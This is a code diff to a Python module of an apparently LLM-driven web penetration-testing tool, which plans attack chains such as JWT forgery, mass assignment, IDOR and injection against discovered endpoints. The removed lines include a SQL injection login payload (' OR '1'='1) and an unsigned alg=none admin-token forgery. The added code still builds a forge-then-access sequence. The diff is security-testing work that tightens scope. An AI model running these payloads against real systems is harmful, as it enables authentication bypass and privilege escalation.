@@ -1,33 +1,17 @@
-"""The reasoning stage: Reason -> (propose) -> hand to validator to Act/Observe.
+"""Reason over normalized observations and build validation hypotheses.
 
-For each target chain pattern (config.CHAIN_DEFINITIONS), it checks whether the
-normalized recon findings support the family. Families with a bounded request
-template use that template; other families ask the LLM for executable HTTP steps
-in the schema the validator understands (method/path/headers/body/extract/expect/note).
-
-This module is FULLY GENERIC — it works against any web application, not just
-OWASP Juice Shop. The LLM is given ONLY the actual discovered endpoints and must
-reason about them without any app-specific hints or hardcoded paths.
-
-## Strategy (v2 — confidence-based, try-LLM-first)
-
-1. The LLM is asked for a **confidence score** (0.0–1.0) alongside its steps.
-2. If confidence ≥ threshold, the LLM-generated steps are tried **first** against
-   the live target. If they fail, the curated fallback steps are tried as a
-   second attempt.
-3. If confidence < threshold, the curated fallback steps are tried first. If
-   they fail, the LLM-generated steps are tried as a second attempt (because a
-   low-confidence LLM proposal may still discover something novel).
-4. Curated fallbacks are derived dynamically from the discovered endpoints, not
-   hardcoded for any specific application.
-
-This keeps the model tied to observed request shape while retaining bounded
-templates for families where the payload and required effect are known.
+The unattended pipeline's limited families are handled by
+`reasoning.chain_contracts`: deterministic contracts bind structured route and
+field evidence to profile-described request/response conventions. The model
+does not produce executable plans for those families. Other catalog families
+remain research/advisory code and may use the legacy model proposal path when
+called directly; they are not part of the live limited-scope pipeline.
 """
 
 import json
 import math
 import re
+import secrets
 import time as _time_mod
 import urllib.parse
 from reasoning.llm_client import ask_llm
@@ -72,9 +56,9 @@ CRITICAL RULES:
    follow that request contract in the proposed step; do not replace JSON with form encoding.
 6. Check authentication and state prerequisites. Do not use a password-change route as a login
    route, and do not propose a protected action unless an earlier step obtains a session or token.
-7. For mass assignment, use one privilege field supported by the adapter or findings. Do not
-   send both `role` and `isAdmin` unless the evidence supports both. Assert the exact assigned
-   privilege in the registration response when that response exposes it.
+7. For mass assignment, use only privilege fields explicitly supported by the profile or
+   observed operation semantics. Do not invent a second privilege field. Assert the exact
+   configured privilege value when the registration response exposes it.
 8. For JWT privilege escalation, include an ordinary-token control request to the SAME protected
    resource before the forge step. It must expect an authentication denial (401/403 or a login
    redirect). Then use the forged token on that resource and confirm a specific protected effect.
@@ -115,10 +99,11 @@ CRITICAL RULES:
 ## Special step for JWT forgery (only for token-forgery chains)
 Instead of the HTTP keys above, a step may forge a token locally:
   {"action": "forge_jwt", "strategy": "none",
-   "source": "{{token}}", "overrides": {"data": {"role": "admin"}},
-   "bind": "forged_token", "note": "forge an admin token"}
-Then a later HTTP step uses {"Authorization": "Bearer {{forged_token}}"}.
-Strategies: "none" (unsigned), "hs256_secret", "rs256_key". Use "none" when unsure.
+   "source": "{{captured_token}}",
+   "overrides": {"<profile-defined-claim-path>": "<profile-defined-value>"},
+   "bind": "candidate_token", "note": "apply the configured token test"}
+Use only the strategy, claim paths, and values specified by the application contract.
+The later HTTP step must use the configured header and prefix.
 
 ## Response shape (follow this FORMAT exactly — do NOT copy its example values)
 {
@@ -145,9 +130,10 @@ Strategies: "none" (unsigned), "hs256_secret", "rs256_key". Use "none" when unsu
 2. If no plausible chain of this pattern exists in the findings, respond exactly:
    {"plausible": false, "confidence": 0.0, "reasoning": "<why not>"}
 3. The "confidence" field (0.0 to 1.0) must reflect ONLY the evidence from the findings above.
-4. For mass-assignment chains, include the privileged field (e.g. "role": "admin") in
-   the registration body.
-5. For SQLi auth bypass, use a standard injection payload like: ' OR '1'='1
+4. For mass-assignment chains, use only privilege fields and values supplied by the
+   application contract or explicit operation metadata. Abstain when the value is unknown.
+5. For input probes, follow the configured probe policy and observed request format. Do not
+   substitute a memorized payload when the application contract does not authorize it.
 """
 
 
@@ -337,7 +323,7 @@ _CHAIN_SIGNAL_TERMS = {
     "ssrf_to_internal_metadata": ("fetch", "proxy", "webhook", "url", "import"),
     "cors_misconfig_to_data_theft": ("api", "user", "profile", "account", "cors"),
     "open_redirect_to_auth_theft": ("redirect", "callback", "return", "next", "oauth"),
-    "idor_to_account_takeover": ("user", "profile", "account", "order", "basket"),
+    "idor_to_account_takeover": ("user", "profile", "account", "order", "object", "resource"),
     "multi_session_idor_read": ("object", "record", "resource", "idor", "bola"),
     "ssti_to_rce": ("render", "template", "preview", "search", "query", "greeting"),
     "python_eval_to_rce": ("python", "flask", "werkzeug", "eval", "exec", "execute",
@@ -470,6 +456,32 @@ def _chain_has_signal(chain_type: str, findings: list[dict]) -> bool:
 
 def _chain_is_supported(chain_type: str, findings: list[dict], profile: str) -> bool:
     """Require positive evidence and request conventions before planning a family."""
+    if chain_type == "jwt_forgery_to_admin":
+        profile_spec = get_profile(profile)
+        workflow = profile_spec.get("jwt_workflow")
+        login_values = profile_spec.get("login_field_values")
+        if not isinstance(workflow, dict) or not isinstance(login_values, dict):
+            return False
+        expected = (
+            (profile_spec.get("login_path"), profile_spec.get("login_method")),
+            (profile_spec.get("protected_path"), profile_spec.get("protected_method")),
+        )
+        for expected_path, expected_method in expected:
+            if not isinstance(expected_path, str) or not expected_path:
+                return False
+            route = _route_path(expected_path)
+            method = str(expected_method or "").upper()
+            if not any(
+                    isinstance(item, dict)
+                    and item.get("type") in {
+                        "endpoint", "hidden_endpoint", "discovered_endpoint", "declared_endpoint",
+                    }
+                    and _route_path(_clean_path(item.get("value"))) == route
+                    and isinstance(item.get("detail"), dict)
+                    and str(item["detail"].get("method") or "").upper() == method
+                    for item in findings):
+                return False
+        return True
     if chain_type == "multi_session_idor_read":
         workflow = get_profile(profile).get("idor_workflow")
         if not isinstance(workflow, dict):
@@ -497,16 +509,42 @@ def _chain_is_supported(chain_type: str, findings: list[dict], profile: str) -> 
     if chain_type in {"nosql_injection_login", "credential_login"}:
         return _chain_has_signal(chain_type, findings)
     if chain_type == "mass_assignment_to_admin":
-        privilege_fields = set(get_profile(profile).get("privilege_fields", ()))
-        for finding in findings:
-            detail = finding.get("detail") if isinstance(finding.get("detail"), dict) else {}
-            for key in ("input_names", "body_fields", "parameter_names"):
-                values = detail.get(key) or []
-                if isinstance(values, str):
-                    values = [values]
-                privilege_fields.update(str(value) for value in values
-                                        if str(value) in {"role", "isAdmin", "admin"})
-        return bool(privilege_fields) and _infer_register_path(findings, profile) is not None
+        profile_spec = get_profile(profile)
+        privilege_values = profile_spec.get("privilege_values", {})
+        privilege_fields = set(profile_spec.get("privilege_fields", ()))
+        privilege_fields.update(privilege_values if isinstance(privilege_values, dict) else ())
+        expected_routes = (
+            ("register_path", "register_method", "POST"),
+            ("login_path", "login_method", "POST"),
+            ("protected_path", "protected_method", "GET"),
+        )
+        routes_match = True
+        for path_key, method_key, default_method in expected_routes:
+            expected_path = profile_spec.get(path_key)
+            expected_method = str(profile_spec.get(method_key) or default_method).upper()
+            if not isinstance(expected_path, str) or not expected_path:
+                routes_match = False
+                break
+            matching = [item for item in findings if isinstance(item, dict)
+                        and item.get("type") in {"endpoint", "hidden_endpoint",
+                                                  "discovered_endpoint", "declared_endpoint"}
+                        and _route_path(_clean_path(item.get("value"))) == _route_path(expected_path)]
+            if not any(
+                    isinstance(item.get("detail"), dict)
+                    and str(item["detail"].get("method") or "").upper() == expected_method
+                    for item in matching):
+                routes_match = False
+                break
+        configured_values = profile_spec.get("privilege_values", {})
+        complete_profile = (
+            isinstance(profile_spec.get("registration_assertion"), dict)
+            and bool(profile_spec.get("registration_assertion"))
+            and isinstance(profile_spec.get("admin_confirmation"), dict)
+            and bool(profile_spec.get("admin_confirmation"))
+            and isinstance(configured_values, dict)
+            and bool(privilege_fields & set(configured_values))
+        )
+        return bool(privilege_fields) and complete_profile and routes_match
     return bool(get_profile(profile).get("allow_unsignaled_chains") or
                 _chain_has_signal(chain_type, findings))
 
@@ -544,6 +582,103 @@ def _fallback_is_route_bound(hypothesis: Hypothesis, findings: list[dict]) -> bo
 def _unique_id() -> str:
     """Generate a unique string per run (used for registration email uniqueness)."""
     return str(int(_time_mod.time() * 1000))
+
+
+def _build_profile_jwt_hypothesis(findings: list[dict], profile_spec: dict) -> Hypothesis | None:
+    """Build a bounded JWT test only from explicitly supplied contract values."""
+    workflow = profile_spec.get("jwt_workflow")
+    login_path = profile_spec.get("login_path")
+    protected_path = profile_spec.get("protected_path")
+    login_values = profile_spec.get("login_field_values")
+    if not isinstance(workflow, dict) or not isinstance(login_values, dict):
+        return None
+    required = (
+        login_path, protected_path, workflow.get("token_path"),
+        workflow.get("auth_header"), workflow.get("strategy"),
+    )
+    if not all(isinstance(value, str) and value for value in required):
+        return None
+
+    runtime_secrets = {}
+    login_body = {}
+    for index, (field, value) in enumerate(sorted(login_values.items())):
+        variable = f"jwt_login_value_{index + 1}"
+        login_body[field] = "{{" + variable + "}}"
+        runtime_secrets[variable] = value
+
+    login_method = str(profile_spec.get("login_method") or "POST").upper()
+    protected_method = str(profile_spec.get("protected_method") or "GET").upper()
+    content_type = str(profile_spec.get("login_content_type") or "")
+    auth_header = workflow["auth_header"]
+    auth_prefix = workflow.get("auth_prefix", "")
+    token_path = workflow["token_path"]
+    baseline_statuses = list(workflow["baseline_denial_statuses"])
+    success_statuses = list(workflow["success_statuses"])
+    confirmation = workflow["confirmation"]
+    strategy = workflow["strategy"]
+    overrides = workflow["claim_overrides"]
+    steps = [
+        {
+            "step_id": "ordinary-login",
+            "method": login_method,
+            "path": login_path,
+            "headers": {"Content-Type": content_type},
+            "body": login_body,
+            "expect": {"json_has": token_path},
+            "extract": {"ordinary_session_token": token_path},
+        },
+        {
+            "step_id": "ordinary-access-control",
+            "method": protected_method,
+            "path": protected_path,
+            "headers": {
+                auth_header: auth_prefix + "{{ordinary_session_token}}",
+            },
+            "expect": {"status_in": baseline_statuses},
+            "principal_control": "privilege_denied",
+            "note": "The ordinary session must be denied on the protected read.",
+        },
+        {
+            "step_id": "local-token-candidate",
+            "action": "forge_jwt",
+            "strategy": strategy,
+            "source": "{{ordinary_session_token}}",
+            "overrides": overrides,
+            "bind": "candidate_session_token",
+        },
+        {
+            "step_id": "protected-read-with-candidate",
+            "method": protected_method,
+            "path": protected_path,
+            "headers": {
+                auth_header: auth_prefix + "{{candidate_session_token}}",
+            },
+            "expect": {"status_in": success_statuses},
+            "confirm": confirmation,
+            "principal_control_target": True,
+        },
+    ]
+    route_paths = {_route_path(login_path), _route_path(protected_path)}
+    used = [
+        item for item in findings
+        if isinstance(item, dict)
+        and item.get("type") in {
+            "endpoint", "hidden_endpoint", "discovered_endpoint", "declared_endpoint",
+        }
+        and _route_path(_clean_path(item.get("value"))) in route_paths
+    ]
+    return Hypothesis(
+        chain_type="jwt_forgery_to_admin",
+        findings_used=used,
+        reasoning=(
+            "The supplied application contract defines an ordinary login, a protected read, "
+            "a bounded unsigned-token test, and an exact privileged response effect."
+        ),
+        steps=steps,
+        source="profile_contract",
+        confidence=0.0,
+        runtime_secrets=runtime_secrets,
+    )
 
 
 def _clean_path(val: str | None) -> str | None:
@@ -607,14 +742,15 @@ def _login_route_has_evidence(finding: dict) -> bool:
 
 
 def _infer_login_path(findings: list[dict], profile: str = "generic") -> str | None:
-    """Select an observed login endpoint, never a generic /rest/user route."""
-    preferred = _observed_profile_path(findings, get_profile(profile), "login_path")
+    """Select an observed login endpoint from the profile or request evidence."""
+    profile_spec = get_profile(profile)
+    preferred = _observed_profile_path(findings, profile_spec, "login_path")
     if preferred:
         preferred_finding = next((finding for finding in findings
                                   if _route_path(finding.get("value")) == _route_path(preferred)), None)
         if preferred_finding and _login_route_has_evidence(preferred_finding):
             return preferred
-    submission = _infer_login_submission(findings)
+    submission = _infer_login_submission(findings, profile=profile)
     if submission:
         return submission["path"]
     candidates = []
@@ -632,10 +768,13 @@ def _infer_login_path(findings: list[dict], profile: str = "generic") -> str | N
     return min(candidates)[2] if candidates else None
 
 
-def _infer_login_submission(findings: list[dict]) -> dict | None:
+def _infer_login_submission(findings: list[dict], profile: str = "generic") -> dict | None:
     """Return a discovered POST login route and its observed request shape."""
-    user_names = {"email", "username", "user", "login"}
-    password_names = {"password", "pass", "pwd"}
+    profile_spec = get_profile(profile)
+    user_names = {"email", "username", "user", "login",
+                  str(profile_spec.get("login_identity_field") or "email").casefold()}
+    password_names = {"password", "pass", "pwd",
+                      str(profile_spec.get("login_password_field") or "password").casefold()}
     candidates = []
     for finding in findings:
         if finding.get("type") not in ("endpoint", "hidden_endpoint", "discovered_endpoint",
@@ -732,7 +871,7 @@ def _infer_protected_path(findings: list[dict], skip: set | None = None,
             continue
         route = _route_path(v)
         protected_name = any(kw in route for kw in (
-            "/admin", "/users", "/basket", "/account", "/profile", "/dashboard", "/manage"
+            "/admin", "/users", "/account", "/profile", "/dashboard", "/manage"
         ))
         if protected_name and (route not in {_route_path(s) for s in clean_skip}
                                or _finding_status(f) in (401, 403)):
@@ -744,7 +883,7 @@ def _infer_protected_path(findings: list[dict], skip: set | None = None,
         route = _route_path(v)
         if (route not in {_route_path(s) for s in clean_skip}
                 and _finding_status(f) in (401, 403)
-                and any(part in route for part in ("/admin", "/users", "/basket", "/profile"))):
+                and any(part in route for part in ("/admin", "/users", "/profile"))):
             return v
     return None
 
@@ -806,13 +945,13 @@ def _infer_redirect_path(findings: list[dict]) -> str:
     return "/login?next="
 
 
-def _infer_profile_update_path(findings: list[dict]) -> str:
+def _infer_profile_update_path(findings: list[dict]) -> str | None:
     """Find an endpoint for user profile or settings modification."""
     for f in findings:
         v = _clean_path(f.get("value", ""))
         if any(kw in v.lower() for kw in ("/user", "/profile", "/account", "/settings")):
             return v
-    return "/api/users/1"
+    return None
 
 
 def _infer_template_path(findings: list[dict]) -> str:
@@ -915,8 +1054,9 @@ def _build_multi_session_idor_hypothesis(findings: list[dict], profile_spec: dic
         create_path = (_clean_path(workflow["create_path"])
                        if isinstance(workflow.get("create_path"), str) else None)
         object_path = _clean_path(workflow["object_path"])
-        email_field = workflow["email_field"]
+        identity_field = workflow["identity_field"]
         password_field = workflow["password_field"]
+        identity_template = workflow["identity_template"]
         auth_header = workflow["auth_header"]
         auth_prefix = workflow["auth_prefix"]
         token_path = workflow["token_path"]
@@ -933,7 +1073,7 @@ def _build_multi_session_idor_hypothesis(findings: list[dict], profile_spec: dic
     if (create_mode not in {"request", "owner_login"}
             or not all(isinstance(value, str) and value for value in (
             register_path, login_path, object_path, token_path,
-            email_field, password_field, auth_header, registration_id_path,
+            identity_field, password_field, identity_template, auth_header, registration_id_path,
             actor_id_path, object_id_path, owner_id_path,
             )) or not isinstance(auth_prefix, str)):
         return None
@@ -945,12 +1085,11 @@ def _build_multi_session_idor_hypothesis(findings: list[dict], profile_spec: dic
         return None
 
     uid = _unique_id()
-    domain = str(profile_spec.get("registration_domain") or "example.test")
     repeat_field = profile_spec.get("registration_repeat_field")
     credentials = {
-        "owner_email": f"idor_owner_{uid}@{domain}",
+        "owner_identity": identity_template.format(principal="owner", run=uid),
         "owner_password": f"Check-{uid}-Owner!",
-        "actor_email": f"idor_actor_{uid}@{domain}",
+        "actor_identity": identity_template.format(principal="actor", run=uid),
         "actor_password": f"Check-{uid}-Actor!",
     }
     if create_mode == "request":
@@ -958,7 +1097,7 @@ def _build_multi_session_idor_hypothesis(findings: list[dict], profile_spec: dic
     headers = {"Content-Type": "application/json"}
 
     def registration_body(identity: str) -> dict:
-        body = {email_field: "{{" + identity + "_email}}",
+        body = {identity_field: "{{" + identity + "_identity}}",
                 password_field: "{{" + identity + "_password}}"}
         if isinstance(repeat_field, str) and repeat_field:
             body[repeat_field] = "{{" + identity + "_password}}"
@@ -969,14 +1108,16 @@ def _build_multi_session_idor_hypothesis(findings: list[dict], profile_spec: dic
 
     bound_object_path = re.sub(r"\{[^{}]+\}", "{{object_id}}", object_path)
     steps = [
-        {"step_id": "OWNER-REGISTER", "method": "POST", "path": register_path,
+        {"step_id": "OWNER-REGISTER", "principal_label": "owner",
+         "method": "POST", "path": register_path,
          "headers": headers, "body": registration_body("owner"),
          "expect": {"status_in": [200, 201]},
          "extract": {"owner_id": registration_id_path},
          "note": "Create the first fresh regular test account"},
-        {"step_id": "OWNER-LOGIN", "method": "POST", "path": login_path,
+        {"step_id": "OWNER-LOGIN", "principal_label": "owner",
+         "method": "POST", "path": login_path,
          "headers": headers,
-         "body": {email_field: "{{owner_email}}", password_field: "{{owner_password}}"},
+         "body": {identity_field: "{{owner_identity}}", password_field: "{{owner_password}}"},
          "expect": {"status": 200},
          "extract": {"owner_token": token_path,
                      **({"object_id": object_id_path}
@@ -987,7 +1128,8 @@ def _build_multi_session_idor_hypothesis(findings: list[dict], profile_spec: dic
     ]
     if create_mode == "request":
         steps.append({
-            "step_id": "OWNER-CREATE", "method": "POST", "path": create_path,
+            "step_id": "OWNER-CREATE", "principal_label": "owner",
+            "method": "POST", "path": create_path,
             "headers": {**session_header("owner_token"), **headers},
             "body": {marker_field: "{{owner_marker}}"},
             "expect": {"status_in": [200, 201], "json_equals": {
@@ -1001,11 +1143,13 @@ def _build_multi_session_idor_hypothesis(findings: list[dict], profile_spec: dic
     if create_mode == "request":
         owner_read_expect["json_equals"][marker_path] = "{{owner_marker}}"
     steps.extend([
-        {"step_id": "OWNER-READ", "method": "GET", "path": bound_object_path,
+        {"step_id": "OWNER-READ", "principal_label": "owner",
+         "method": "GET", "path": bound_object_path,
          "headers": session_header("owner_token"), "body": None,
          "expect": owner_read_expect,
          "note": "Check that the owner can read the object"},
-        {"step_id": "ACTOR-REGISTER", "method": "POST", "path": register_path,
+        {"step_id": "ACTOR-REGISTER", "principal_label": "actor",
+         "method": "POST", "path": register_path,
          "headers": headers, "body": registration_body("actor"),
          "expect": {"status_in": [200, 201]},
          "extract": ({
@@ -1013,9 +1157,10 @@ def _build_multi_session_idor_hypothesis(findings: list[dict], profile_spec: dic
              **({"principal_role": actor_role_path} if actor_role_path else {}),
          } if principal_id_source == "registration" else {}),
          "note": "Create a second, distinct regular test account"},
-        {"step_id": "ACTOR-LOGIN", "method": "POST", "path": login_path,
+        {"step_id": "ACTOR-LOGIN", "principal_label": "actor",
+         "method": "POST", "path": login_path,
          "headers": headers,
-         "body": {email_field: "{{actor_email}}", password_field: "{{actor_password}}"},
+         "body": {identity_field: "{{actor_identity}}", password_field: "{{actor_password}}"},
          "expect": {"status": 200},
          "extract": {
              "actor_token": token_path,
@@ -1025,7 +1170,8 @@ def _build_multi_session_idor_hypothesis(findings: list[dict], profile_spec: dic
                 if actor_role_path and principal_id_source == "login" else {}),
          },
          "note": "Sign in as the second user and record its regular-user identity"},
-        {"step_id": "ACTOR-READ", "method": "GET", "path": bound_object_path,
+        {"step_id": "ACTOR-READ", "principal_label": "actor",
+         "method": "GET", "path": bound_object_path,
          "headers": session_header("actor_token"), "body": None,
          "expect": {"status": 200},
          "confirm": {
@@ -1054,7 +1200,7 @@ def _get_fallback_hypotheses(findings: list[dict], profile: str = "generic") -> 
     profile_spec = get_profile(profile)
     observed_login_path = _infer_login_path(findings, profile)
     login_path = observed_login_path or "/login"
-    login_submission = _infer_login_submission(findings)
+    login_submission = _infer_login_submission(findings, profile=profile)
     register_path = _infer_register_path(findings, profile) or "/register"
     observed_protected_path = _infer_protected_path(
         findings, skip={login_path, register_path}, profile=profile
@@ -1094,20 +1240,59 @@ def _get_fallback_hypotheses(findings: list[dict], profile: str = "generic") -> 
     reg_domain = profile_spec["registration_domain"]
     reg_email = f"test_{uid}@{reg_domain}"
     reg_username = f"testuser_{uid}"
-    reg_pass = "Password123!"
+    reg_pass = "Aa1!" + secrets.token_urlsafe(24)
     registration_fields = set(profile_spec.get("registration_fields", ()))
-    registration_body = {"email": reg_email, "password": reg_pass}
-    if "username" in registration_fields:
-        registration_body["username"] = reg_username
+    observed_privilege_fields = set()
+    registration_evidence = next((finding for finding in findings
+                                  if isinstance(finding, dict)
+                                  and _route_path(_clean_path(finding.get("value")))
+                                  == _route_path(register_path)
+                                  and isinstance(finding.get("detail"), dict)
+                                  and str(finding["detail"].get("method") or "").upper()
+                                  == str(profile_spec.get("register_method") or "POST").upper()), None)
+    if isinstance(registration_evidence, dict):
+        detail = registration_evidence.get("detail") if isinstance(
+            registration_evidence.get("detail"), dict) else {}
+        for key in ("input_names", "body_fields", "parameter_names"):
+            values = detail.get(key) or []
+            if isinstance(values, str):
+                values = [values]
+            if isinstance(values, (list, tuple, set)):
+                registration_fields.update(str(value) for value in values if isinstance(value, str))
+        semantics = detail.get("field_semantics")
+        if isinstance(semantics, dict):
+            observed_privilege_fields.update(
+                field for field, meaning in semantics.items()
+                if isinstance(field, str)
+                and str(meaning).casefold() in {"privilege", "authorization_level"}
+            )
+    # Keep generated test credentials out of the deterministic plan. The
+    # validator substitutes these runtime-only values immediately before use.
+    identity_field = str(profile_spec.get("registration_identity_field") or "email")
+    password_field = str(profile_spec.get("registration_password_field") or "password")
+    login_identity_field = str(profile_spec.get("login_identity_field") or identity_field)
+    login_password_field = str(profile_spec.get("login_password_field") or password_field)
+    identity_value = "{{reg_email}}" if identity_field.casefold() in {"email", "e-mail"} else "{{reg_username}}"
+    registration_body = {identity_field: identity_value, password_field: "{{reg_pass}}"}
+    registration_body.update(profile_spec.get("registration_field_values", {}))
     repeat_field = profile_spec.get("registration_repeat_field")
     if repeat_field in registration_fields:
-        registration_body[repeat_field] = reg_pass
-    for field in profile_spec.get("privilege_fields", ()):
+        registration_body[repeat_field] = "{{reg_pass}}"
+    for field in set(profile_spec.get("privilege_fields", ())) | observed_privilege_fields:
         if field in registration_fields:
-            registration_body[field] = True if field == "isAdmin" else "admin"
+            if field in profile_spec.get("privilege_values", {}):
+                registration_body[field] = profile_spec["privilege_values"][field]
     token_path = profile_spec.get("token_paths", ("token",))[0]
-    register_format = _request_format_for_path(register_path, findings)
-    login_format = _request_format_for_path(login_path, findings)
+    def request_format(path, content_type_key):
+        configured = str(profile_spec.get(content_type_key) or "").casefold()
+        if "json" in configured:
+            return "json"
+        if "x-www-form-urlencoded" in configured:
+            return "form"
+        return _request_format_for_path(path, findings)
+
+    register_format = request_format(register_path, "register_content_type")
+    login_format = request_format(login_path, "login_content_type")
     register_headers = {
         "Content-Type": "application/x-www-form-urlencoded"
         if register_format == "form" else "application/json"
@@ -1117,23 +1302,18 @@ def _get_fallback_hypotheses(findings: list[dict], profile: str = "generic") -> 
         if login_format == "form" else "application/json"
     }
     login_fields = tuple(profile_spec.get("login_fields", ()))
-    if login_submission:
-        login_fields = (login_submission["username_field"], login_submission["password_field"])
     if not login_fields:
-        login_fields = ("email", "password")
-    login_body = {field: reg_email if field == "email" else
-                  reg_username if field in {"username", "user", "login"} else reg_pass
-                  for field in login_fields}
+        login_fields = (login_identity_field, login_password_field)
+    login_body = dict(profile_spec.get("login_field_values", {}))
+    for field in login_fields:
+        if field == login_identity_field:
+            login_body[field] = identity_value
+        elif field == login_password_field:
+            login_body[field] = "{{reg_pass}}"
     registration_expect = {"status_in": [200, 201]}
     if isinstance(profile_spec.get("registration_assertion"), dict):
         registration_expect["json_equals"] = dict(profile_spec["registration_assertion"])
     registration_extract = {}
-    if isinstance(profile_spec.get("registration_assertion"), dict):
-        role_path = next((str(path) for path in profile_spec["registration_assertion"]
-                          if str(path).rsplit(".", 1)[-1].casefold()
-                          in {"role", "privilege", "isadmin", "admin"}), None)
-        if role_path:
-            registration_extract["principal_role"] = role_path
 
     login_expect = {"status_in": [200, 201]}
     if token_path and login_format != "form":
@@ -1153,7 +1333,7 @@ def _get_fallback_hypotheses(findings: list[dict], profile: str = "generic") -> 
         protected_expect = {"status": 200, "body_differs_from_unauthenticated": True}
 
     mass_assignment_steps = [{
-        "method": "POST",
+        "method": str(profile_spec.get("register_method") or "POST").upper(),
         "path": register_path,
         "headers": register_headers,
         "body": dict(registration_body),
@@ -1163,9 +1343,12 @@ def _get_fallback_hypotheses(findings: list[dict], profile: str = "generic") -> 
         "note": f"Register at {register_path} and check the exact returned privilege field",
     }]
     if observed_login_path and observed_protected_path:
+        auth_header = str(profile_spec.get("auth_header") or "Authorization")
+        auth_prefix = str(profile_spec.get("auth_prefix") or "")
+        protected_method = str(profile_spec.get("protected_method") or "GET").upper()
         mass_assignment_steps.extend([
             {
-                "method": "POST",
+                "method": str(profile_spec.get("login_method") or "POST").upper(),
                 "path": observed_login_path,
                 "headers": login_headers,
                 "body": dict(login_body),
@@ -1175,9 +1358,11 @@ def _get_fallback_hypotheses(findings: list[dict], profile: str = "generic") -> 
                 "note": "Log in with the newly registered account and require the profile's token field",
             },
             {
-                "method": "GET",
+                "method": protected_method,
                 "path": observed_protected_path,
-                "headers": {} if login_format == "form" else {"Authorization": "Bearer {{token}}"},
+                "headers": {} if login_format == "form" else {
+                    auth_header: f"{auth_prefix}{{{{token}}}}"
+                },
                 "body": None,
                 "expect": dict(protected_expect),
                 **({"confirm": dict(admin_confirmation)} if has_admin_confirmation else {}),
@@ -1302,42 +1487,19 @@ def _get_fallback_hypotheses(findings: list[dict], profile: str = "generic") -> 
                 },
             ],
         ),
-        "jwt_forgery_to_admin": Hypothesis(
-            chain_type="jwt_forgery_to_admin",
-            findings_used=findings,
-            reasoning=(
-                f"Fallback: obtain a JWT from {login_path}, forge an unsigned alg=none "
-                f"token with admin claims, then access {protected_path}."
-            ),
-            confidence=0.5,
-            source="fallback",
-            steps=[
-                {
-                    "method": "POST",
-                    "path": login_path,
-                    "headers": {"Content-Type": "application/json"},
-                    "body": {"email": "' OR '1'='1", "password": "x", "username": "' OR '1'='1"},
-                    "extract": {"token": "token"},
-                    "expect": {"status_in": [200, 201]},
-                    "note": "Obtain a baseline JWT token",
-                },
-                {
-                    "action": "forge_jwt",
-                    "strategy": "none",
-                    "source": "{{token}}",
-                    "overrides": {"data": {"role": "admin", "email": "admin@example.com"}},
-                    "bind": "forged_token",
-                    "note": "Forge unsigned JWT (alg=none) with admin role claim",
-                },
-                {
-                    "method": "GET",
-                    "path": protected_path,
-                    "headers": {"Authorization": "Bearer {{forged_token}}"},
-                    "body": None,
-                    "expect": {"status_in": [200, 201]},
-                    "note": f"Access {protected_path} with forged admin token",
-                },
-            ],
+        "jwt_forgery_to_admin": (
+            _build_profile_jwt_hypothesis(findings, profile_spec)
+            or Hypothesis(
+                chain_type="jwt_forgery_to_admin",
+                findings_used=findings,
+                reasoning=(
+                    "No JWT test was proposed because the selected application profile "
+                    "does not provide a complete login, token, access-control, and effect contract."
+                ),
+                confidence=0.0,
+                source="abstained",
+                steps=[],
+            )
         ),
         "mass_assignment_to_admin": Hypothesis(
             chain_type="mass_assignment_to_admin",
@@ -1352,6 +1514,8 @@ def _get_fallback_hypotheses(findings: list[dict], profile: str = "generic") -> 
             confidence=0.5,
             source="fallback",
             steps=mass_assignment_steps,
+            runtime_secrets={"reg_email": reg_email, "reg_pass": reg_pass,
+                             "reg_username": reg_username},
         ),
         "path_traversal_to_secret_leak": Hypothesis(
             chain_type="path_traversal_to_secret_leak",
@@ -2111,7 +2275,6 @@ def generate_hypotheses(findings: list[dict], threshold: float | None = None,
                 and not finding.get("spa_fallback")
                 and finding.get("type") != "spa_fallback_group"]
 
-    fallback_by_type = _get_fallback_hypotheses(findings, profile=profile)
     hypotheses: list[Hypothesis] = []
     if not findings:
         return hypotheses
@@ -2136,6 +2299,28 @@ def generate_hypotheses(findings: list[dict], threshold: float | None = None,
     for chain in excluded:
         print(f"[react_loop] skipping {chain}: incompatible with observed stack metadata")
 
+    # The two production families use the same deterministic contract path
+    # whether callers request the legacy react loop or the RAG wrapper. This
+    # prevents a separate public API path from reintroducing model-authored
+    # executable plans.
+    from config.settings import LIMITED_AUTOMATED_CHAIN_TYPES
+    deterministic_chains = [chain for chain in active_chains
+                            if chain in LIMITED_AUTOMATED_CHAIN_TYPES]
+    deterministic = []
+    if deterministic_chains:
+        from reasoning.chain_contracts import generate_deterministic_hypotheses
+        deterministic = generate_deterministic_hypotheses(
+            findings, profile=profile, target_chains=deterministic_chains,
+        )
+        for hypothesis in deterministic:
+            hypothesis.principal_context = dict(known_principal)
+        active_chains = [chain for chain in active_chains
+                         if chain not in LIMITED_AUTOMATED_CHAIN_TYPES]
+    if not active_chains:
+        return deterministic
+
+    fallback_by_type = _get_fallback_hypotheses(findings, profile=profile)
+
     if not use_llm:
         bounded_hypotheses = [fallback_by_type[chain] for chain in active_chains
                               if chain in fallback_by_type
@@ -2147,14 +2332,13 @@ def generate_hypotheses(findings: list[dict], threshold: float | None = None,
             hypothesis.fallback_steps = ensure_chain_controls(
                 hypothesis.chain_type, hypothesis.fallback_steps,
             )
-        return bounded_hypotheses
+        return deterministic + bounded_hypotheses
 
     for chain_type in active_chains:
         if not _chain_is_supported(chain_type, findings, profile):
             print(f"[react_loop] skipping {chain_type}: no supporting recon signal")
             continue
-        if chain_type in {"nosql_injection_login", "credential_login", "python_eval_to_rce",
-                          "mass_assignment_to_admin", "multi_session_idor_read"}:
+        if chain_type in {"nosql_injection_login", "credential_login", "python_eval_to_rce"}:
             bounded = fallback_by_type.get(chain_type)
             if bounded and _fallback_is_route_bound(bounded, findings):
                 hypotheses.append(bounded)
@@ -2268,6 +2452,7 @@ def generate_hypotheses(findings: list[dict], threshold: float | None = None,
         hypotheses = [fallback_by_type[c] for c in active_chains
                       if c in fallback_by_type and
                       _fallback_is_route_bound(fallback_by_type[c], findings) and
+                      _chain_is_supported(c, findings, profile) and
                       (get_profile(profile).get("allow_unsignaled_chains") or _chain_has_signal(c, findings))]
         for hypothesis in hypotheses:
             hypothesis.principal_context = dict(known_principal)
@@ -2276,21 +2461,4 @@ def generate_hypotheses(findings: list[dict], threshold: float | None = None,
                 hypothesis.chain_type, hypothesis.fallback_steps,
             )
 
-    return hypotheses
-
-
-if __name__ == "__main__":
-    # Sample building-block findings a recon run might surface for Juice Shop.
-    sample_findings = [
-        {"type": "endpoint", "value": "/rest/user/login", "source": "ffuf",
